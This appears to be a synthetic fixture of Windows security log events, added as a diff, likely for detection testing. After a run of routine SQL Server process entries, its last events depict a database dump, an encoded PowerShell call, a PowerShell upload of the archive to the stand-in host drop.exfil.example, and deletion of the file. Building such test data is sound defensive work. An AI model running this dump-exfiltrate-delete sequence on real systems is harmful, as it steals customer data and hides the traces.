@@ -1,0 +1,241 @@
+[
+  {
+    "timestamp": "2026-04-05T01:45:00Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:46:20Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:47:40Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:49:00Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:50:20Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:51:40Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:53:00Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:54:20Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:55:40Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:57:00Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:58:20Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T01:59:40Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:01:00Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:02:20Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:03:40Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:05:00Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:06:20Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:07:40Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "sql_service",
+    "process_name": "sqlservr.exe",
+    "parent_process": "services.exe",
+    "command_line": "sqlservr.exe -sMSSQLSERVER",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:48:15Z",
+    "event_type": "login_success",
+    "host": "HOST-DB-02",
+    "user": "svc_backup",
+    "source_ip": "10.20.4.18",
+    "destination_ip": "10.20.8.10",
+    "destination_port": 445,
+    "protocol": "smb",
+    "event_id": "4624",
+    "log_source": "Security",
+    "session_id": "SES-8812"
+  },
+  {
+    "timestamp": "2026-04-05T02:49:00Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "svc_backup",
+    "process_name": "cmd.exe",
+    "parent_process": "services.exe",
+    "command_line": "cmd.exe /c sqlcmd -Q \"BACKUP DATABASE Customers TO DISK='C:\\ProgramData\\db_export.bak'\"",
+    "file_path": "C:\\ProgramData\\db_export.bak",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:49:40Z",
+    "event_type": "process_creation",
+    "host": "HOST-DB-02",
+    "user": "svc_backup",
+    "process_name": "powershell.exe",
+    "parent_process": "cmd.exe",
+    "command_line": "powershell.exe -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0AA==",
+    "file_path": "C:\\ProgramData\\db_export.zip",
+    "log_source": "Sysmon"
+  },
+  {
+    "timestamp": "2026-04-05T02:50:12Z",
+    "event_type": "network_connection",
+    "host": "HOST-DB-02",
+    "user": "svc_backup",
+    "process_name": "powershell.exe",
+    "source_ip": "10.20.8.10",
+    "destination_ip": "192.0.2.88",
+    "destination_port": 443,
+    "protocol": "tcp",
+    "command_line": "powershell.exe Invoke-WebRequest -Method Post -Uri https://drop.exfil.example/upload -InFile C:\\ProgramData\\db_export.zip",
+    "file_path": "C:\\ProgramData\\db_export.zip",
+    "log_source": "edge_proxy"
+  },
+  {
+    "timestamp": "2026-04-05T02:50:55Z",
+    "event_type": "file_deleted",
+    "host": "HOST-DB-02",
+    "user": "svc_backup",
+    "process_name": "cmd.exe",
+    "command_line": "cmd.exe /c del /f /q C:\\ProgramData\\db_export.zip",
+    "file_path": "C:\\ProgramData\\db_export.zip",
+    "log_source": "FileAudit"
+  }
+]
